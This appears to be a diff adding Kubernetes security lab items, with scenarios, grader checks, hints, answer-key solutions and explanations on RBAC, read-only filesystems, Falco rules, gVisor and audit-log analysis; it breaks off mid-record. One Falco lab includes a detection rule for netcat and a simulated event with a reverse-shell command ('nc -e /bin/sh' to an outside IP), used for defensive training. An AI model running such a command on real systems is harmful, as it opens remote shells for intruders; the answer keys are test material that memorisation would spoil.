+        "text": "`kubectl edit clusterrole pipeline` and replace the `*` verbs for `networkpolicies` with `get`, `list`, `watch`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "jq -c 'select(.verb == \"delete\") | [.requestReceivedTimestamp, .user.username, .objectRef.resource, .objectRef.namespace + \"/\" + .objectRef.name]' /var/log/kubernetes/audit/audit.log",
+      "echo system:serviceaccount:ci:pipeline > /root/incident/user.txt",
+      "kubectl apply -f /root/backup/default-deny.yaml",
+      "cat <<'EOF' > /root/pipeline-role.yaml\napiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRole\nmetadata:\n  name: pipeline\nrules:\n- apiGroups: [\"apps\"]\n  resources: [\"deployments\"]\n  verbs: [\"get\", \"list\", \"patch\", \"update\"]\n- apiGroups: [\"networking.k8s.io\"]\n  resources: [\"networkpolicies\"]\n  verbs: [\"get\", \"list\", \"watch\"]\nEOF",
+      "kubectl apply -f /root/pipeline-role.yaml",
+      "kubectl auth can-i delete networkpolicies -n prod --as=system:serviceaccount:ci:pipeline"
+    ],
+    "explanation": "Security controls stored as Kubernetes objects are only as strong as the RBAC around them. A pipeline that deploys applications rarely needs to delete NetworkPolicies, and `*` verbs on a security resource let a buggy chart, or an attacker who owns the pipeline, silently remove isolation.\n\nKeep backups of policy objects in Git (GitOps makes drift visible and reverts it), audit `delete` on `networkpolicies`, `validatingadmissionpolicies` and RBAC at least at `Metadata`, and alert on it.",
+    "references": [
+      "https://kubernetes.io/docs/reference/access-authn-authz/rbac/",
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/"
+    ]
+  },
+  {
+    "id": "lab-195",
+    "number": 195,
+    "title": "Make a Python Service Immutable",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "immutability",
+      "securitycontext",
+      "runtime-security"
+    ],
+    "summary": "Lock a Python service's filesystem and privileges while giving it a small in-memory scratch space.",
+    "scenario": "Deployment `api` in namespace `shop` runs a Python service that only needs to write temporary files to `/tmp`. Change it so that:\n\n1. The root filesystem is read-only.\n2. `/tmp` is an `emptyDir` backed by **memory**, limited to **64Mi**.\n3. It runs as UID and GID `10001` with `runAsNonRoot: true`, no privilege escalation and **all** capabilities dropped.\n\nThe Deployment must be ready; writes outside `/tmp` must fail.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      containers:\n      - name: api\n        image: python:3.12-slim\n        command: [\"python3\", \"-m\", \"http.server\", \"8080\"]\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The filesystem is immutable with a bounded scratch space",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].securityContext.readOnlyRootFilesystem",
+            "namespace": "shop",
+            "equals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.volumes[0].emptyDir.medium",
+            "namespace": "shop",
+            "equals": "Memory"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.volumes[0].emptyDir.sizeLimit",
+            "namespace": "shop",
+            "equals": "64Mi"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].volumeMounts[*].mountPath",
+            "namespace": "shop",
+            "equals": "/tmp"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "It runs unprivileged",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.securityContext.runAsUser",
+            "namespace": "shop",
+            "equals": 10001
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.securityContext.runAsGroup",
+            "namespace": "shop",
+            "equals": 10001
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.securityContext.runAsNonRoot",
+            "namespace": "shop",
+            "equals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].securityContext.allowPrivilegeEscalation",
+            "namespace": "shop",
+            "equals": false
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.containers[0].securityContext.capabilities.drop[0]",
+            "namespace": "shop",
+            "equals": "ALL"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "It is ready and cannot be modified",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "status.readyReplicas",
+            "namespace": "shop",
+            "equals": 1
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec deploy/api -n shop -- touch /usr/local/lib/x",
+            "contains": "Read-only file system"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec deploy/api -n shop -- touch /tmp/scratch >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`emptyDir: {medium: Memory, sizeLimit: 64Mi}` creates a tmpfs; its usage counts against the container's memory.",
+        "cost": 10
+      },
+      {
+        "text": "Put `runAsUser`, `runAsGroup` and `runAsNonRoot` in the pod `securityContext`; `readOnlyRootFilesystem`, `allowPrivilegeEscalation` and `capabilities` are container-level.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /root/api.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      securityContext:\n        runAsNonRoot: true\n        runAsUser: 10001\n        runAsGroup: 10001\n      containers:\n      - name: api\n        image: python:3.12-slim\n        command: [\"python3\", \"-m\", \"http.server\", \"8080\"]\n        securityContext:\n          readOnlyRootFilesystem: true\n          allowPrivilegeEscalation: false\n          capabilities:\n            drop: [\"ALL\"]\n        volumeMounts:\n        - name: tmp\n          mountPath: /tmp\n      volumes:\n      - name: tmp\n        emptyDir:\n          medium: Memory\n          sizeLimit: 64Mi\nEOF",
+      "kubectl apply -f /root/api.yaml",
+      "kubectl rollout status deploy/api -n shop",
+      "kubectl exec deploy/api -n shop -- touch /usr/local/lib/x"
+    ],
+    "explanation": "Interpreted languages make drift easy: an attacker can drop a `.py` file into `site-packages` and it runs on the next import. A read-only root filesystem closes that, and a memory-backed `/tmp` gives the application the scratch space it needs without a writable disk path that survives restarts.\n\n`sizeLimit` matters for memory-backed volumes: without it a process can fill the node's memory through `/tmp`. Combine immutability with a non-root UID and no capabilities, and the container offers very little to work with even after a compromise.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/storage/volumes/#emptydir",
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/"
+    ]
+  },
+  {
+    "id": "lab-196",
+    "number": 196,
+    "title": "Load a Team's Falco Rules Directory",
+    "domain": 6,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "configuration"
+    ],
+    "summary": "Add a rules directory managed by another team to Falco's configuration.",
+    "scenario": "The security team ships its Falco rules to `/opt/security/falco/rules.d/` with their own tooling. Falco does not load them yet.\n\n1. Add that directory to `rules_files` in `/etc/falco/falco.yaml`, **after** the existing entries, keeping those.\n2. Make the running Falco load it, then find which pod launched **netcat** according to the team's rules. Write it as `namespace/pod` to `/root/netcat.txt`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: api\n  namespace: shop\n  labels:\n    app: api\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n"
+      ],
+      "files": [
+        {
+          "path": "/opt/security/falco/rules.d/10-netcat.yaml",
+          "content": "- rule: Netcat launched in container\n  desc: Netcat started inside a container, often used for reverse shells.\n  condition: spawned_process and container and proc.name in (nc, ncat, netcat)\n  output: Netcat launched in container (command=%proc.cmdline k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: WARNING\n  tags: [container, network, mitre_command_and_control]\n"
+        },
+        {
+          "path": "/opt/security/falco/rules.d/20-kubectl.yaml",
+          "content": "- rule: Kubernetes client launched in container\n  desc: kubectl was started inside a workload container.\n  condition: spawned_process and container and proc.name = kubectl\n  output: Kubernetes client launched in container (command=%proc.cmdline k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: NOTICE\n  tags: [container, k8s, mitre_discovery]\n"
+        }
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "11:02:13.118204771",
+          "evt.datetime": "2026-01-15T11:02:13.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "nc",
+          "proc.exepath": "/usr/bin/nc",
+          "proc.cmdline": "nc -e /bin/sh 198.51.100.7 4444",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fb98f3627dfc",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "api",
+          "evt.time": "11:04:02.330194021",
+          "evt.datetime": "2026-01-15T11:04:02.330194021Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "kubectl",
+          "proc.exepath": "/tmp/kubectl",
+          "proc.cmdline": "kubectl get secrets -A",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Falco loads the team directory after the defaults",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "rules_files[3]",
+            "equals": "/opt/security/falco/rules.d"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/falco.yaml",
+            "query": "rules_files[0]",
+            "equals": "/etc/falco/falco_rules.yaml"
+          },
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -E \"Warning Netcat launched in container\"",
+            "contains": "k8s_pod=web"
+          },
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -E \"Notice Kubernetes client launched in container\"",
+            "contains": "k8s_pod=api"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The pod is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/netcat.txt",
+            "matches": "^\\s*shop/web\\s*$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`rules_files` is a list of files and directories, loaded in order; files in a directory are loaded alphabetically.",
+        "cost": 5
+      },
+      {
+        "text": "Team rules use macros like `spawned_process` from the default file, so they must come after it.",
+        "cost": 5
+      },
+      {
+        "text": "Restart Falco: `systemctl restart falco`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "sed -i 's#^  - /etc/falco/rules.d$#  - /etc/falco/rules.d\\n  - /opt/security/falco/rules.d#' /etc/falco/falco.yaml",
+      "grep -A5 '^rules_files' /etc/falco/falco.yaml",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep 'Netcat'",
+      "echo shop/web > /root/netcat.txt"
+    ],
+    "explanation": "`rules_files` decides what Falco loads and in which order. Order matters: later files can use and override lists, macros and rules from earlier ones, so shared rules (the defaults) come first and team-specific rules after.\n\nSeparate directories per owner keep responsibilities clear: upgrades rewrite `falco_rules.yaml`, platform engineers own `falco_rules.local.yaml`, and other teams deliver into their own directory without editing anyone else's files.",
+    "references": [
+      "https://falco.org/docs/reference/daemon/config-options/",
+      "https://falco.org/docs/concepts/rules/overriding/"
+    ]
+  },
+  {
+    "id": "lab-197",
+    "number": 197,
+    "title": "Verify Which Workloads Are Really Sandboxed",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "forensics",
+      "crictl",
+      "runtimeclass",
+      "sandbox"
+    ],
+    "summary": "Check with the runtime which pods run under gVisor, and move the rest into the sandbox.",
+    "scenario": "Every workload in namespace `untrusted` is supposed to run in the gVisor sandbox (RuntimeClass `gvisor`, handler `runsc`).\n\n1. Ask the node's container runtime which pods in `untrusted` are **not** running with the `runsc` handler. Write their Deployment names to `/root/unsandboxed.txt`, one per line, sorted.\n2. Fix those Deployments so they run under `gvisor`. All Deployments in `untrusted` must be ready.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: untrusted\n",
+        "apiVersion: node.k8s.io/v1\nkind: RuntimeClass\nmetadata:\n  name: gvisor\nhandler: runsc\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: renderer\n  namespace: untrusted\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: renderer\n  template:\n    metadata:\n      labels:\n        app: renderer\n    spec:\n      runtimeClassName: gvisor\n      containers:\n      - name: renderer\n        image: busybox:1.36\n        command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: scraper\n  namespace: untrusted\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: scraper\n  template:\n    metadata:\n      labels:\n        app: scraper\n    spec:\n      containers:\n      - name: scraper\n        image: python:3.12-slim\n        command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: converter\n  namespace: untrusted\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: converter\n  template:\n    metadata:\n      labels:\n        app: converter\n    spec:\n      containers:\n      - name: converter\n        image: busybox:1.36\n        command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: preview\n  namespace: untrusted\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: preview\n  template:\n    metadata:\n      labels:\n        app: preview\n    spec:\n      runtimeClassName: gvisor\n      containers:\n      - name: preview\n        image: nginx:1.27\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The unsandboxed workloads are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/unsandboxed.txt",
+            "matches": "^converter\\nscraper\\n?$"
+          },
+          {
+            "type": "historyMatches",
+            "pattern": "crictl"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Everything in untrusted runs under gVisor",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "scraper",
+            "query": "spec.template.spec.runtimeClassName",
+            "namespace": "untrusted",
+            "equals": "gvisor"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "converter",
+            "query": "spec.template.spec.runtimeClassName",
+            "namespace": "untrusted",
+            "equals": "gvisor"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "scraper",
+            "query": "status.readyReplicas",
+            "namespace": "untrusted",
+            "equals": 1
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "converter",
+            "query": "status.readyReplicas",
+            "namespace": "untrusted",
+            "equals": 1
+          },
+          {
+            "type": "commandOutput",
+            "command": "crictl pods --namespace untrusted | tail -n +2 | grep -vc runsc",
+            "matches": "^0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`crictl pods --namespace untrusted` has a RUNTIME column: `runsc` or `(default)`.",
+        "cost": 5
+      },
+      {
+        "text": "Pod names start with the Deployment name followed by two hash suffixes.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl patch deploy <name> -n untrusted -p '{\"spec\":{\"template\":{\"spec\":{\"runtimeClassName\":\"gvisor\"}}}}'`",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "crictl pods --namespace untrusted",
+      "crictl pods --namespace untrusted | grep -v runsc | tail -n +2 | awk '{print $6}' | sed -E 's/-[a-z0-9]+-[a-z0-9]+$//' | sort > /root/unsandboxed.txt",
+      "cat /root/unsandboxed.txt",
+      "for d in $(cat /root/unsandboxed.txt); do kubectl patch deploy $d -n untrusted -p '{\"spec\":{\"template\":{\"spec\":{\"runtimeClassName\":\"gvisor\"}}}}'; done",
+      "crictl pods --namespace untrusted"
+    ],
+    "explanation": "The pod spec says what was *requested*; the runtime shows what *runs*. `crictl pods` reports the runtime handler of each sandbox, which is the ground truth for whether gVisor (or Kata) actually isolates a workload.\n\nChecking from the node also catches pods that bypassed your manifests: an old ReplicaSet, a pod created by hand, or a mutating webhook that was supposed to add `runtimeClassName` but failed open. Enforce it with an admission policy for namespaces that must be sandboxed.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/containers/runtime-class/",
+      "https://gvisor.dev/docs/user_guide/containerd/quick_start/"
+    ]
+  },
+  {
+    "id": "lab-198",
+    "number": 198,
+    "title": "Find the Noisiest Secret Reader",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "audit-analysis",
+      "rbac",
+      "jq"
+    ],
+    "summary": "Aggregate audit events to find which identity reads Secrets the most, then remove access it does not need.",
+    "scenario": "Secret access in the audit log (`/var/log/kubernetes/audit/audit.log`) has spiked. Find out who is behind it.\n\n1. Count `get`/`list` requests on `secrets` per user. Write the username with the most requests to `/root/top-reader.txt`.\n2. That identity is a metrics exporter that only needs pods, nodes, services and endpoints. Remove `secrets` from its ClusterRole `exporter`, keeping everything else.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: monitoring\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: payments\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ci\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: exporter\n  namespace: monitoring\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRole\nmetadata:\n  name: exporter\nrules:\n- apiGroups: [\"\"]\n  resources: [\"pods\", \"nodes\", \"services\", \"endpoints\", \"secrets\"]\n  verbs: [\"get\", \"list\", \"watch\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRoleBinding\nmetadata:\n  name: exporter\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: ClusterRole\n  name: exporter\nsubjects:\n- kind: ServiceAccount\n  name: exporter\n  namespace: monitoring\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T00:11:00.120000Z\",\"stageTimestamp\":\"2026-01-14T00:11:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T00:12:00.120000Z\",\"stageTimestamp\":\"2026-01-14T00:12:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T00:13:00.120000Z\",\"stageTimestamp\":\"2026-01-14T00:13:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0021-3c1b-4d2e-8f90-1a2b3c4d0021\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/ci/secrets/registry\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.41\"],\"userAgent\":\"kubectl/v1.31.2\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"ci\",\"apiVersion\":\"v1\",\"name\":\"registry\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T00:45:00.120000Z\",\"stageTimestamp\":\"2026-01-14T00:45:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0022-3c1b-4d2e-8f90-1a2b3c4d0022\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T00:50:00.120000Z\",\"stageTimestamp\":\"2026-01-14T00:50:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0019-3c1b-4d2e-8f90-1a2b3c4d0019\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets/api-db\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:shop:api\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:shop\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.31\"],\"userAgent\":\"api/1.4\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"api-db\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:05:00.120000Z\",\"stageTimestamp\":\"2026-01-14T01:05:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:14:00.120000Z\",\"stageTimestamp\":\"2026-01-14T01:14:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0005-3c1b-4d2e-8f90-1a2b3c4d0005\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:15:00.120000Z\",\"stageTimestamp\":\"2026-01-14T01:15:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0006-3c1b-4d2e-8f90-1a2b3c4d0006\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:16:00.120000Z\",\"stageTimestamp\":\"2026-01-14T01:16:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0007-3c1b-4d2e-8f90-1a2b3c4d0007\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:17:00.120000Z\",\"stageTimestamp\":\"2026-01-14T02:17:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0008-3c1b-4d2e-8f90-1a2b3c4d0008\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:18:00.120000Z\",\"stageTimestamp\":\"2026-01-14T02:18:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0009-3c1b-4d2e-8f90-1a2b3c4d0009\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:19:00.120000Z\",\"stageTimestamp\":\"2026-01-14T02:19:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0023-3c1b-4d2e-8f90-1a2b3c4d0023\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/ci/secr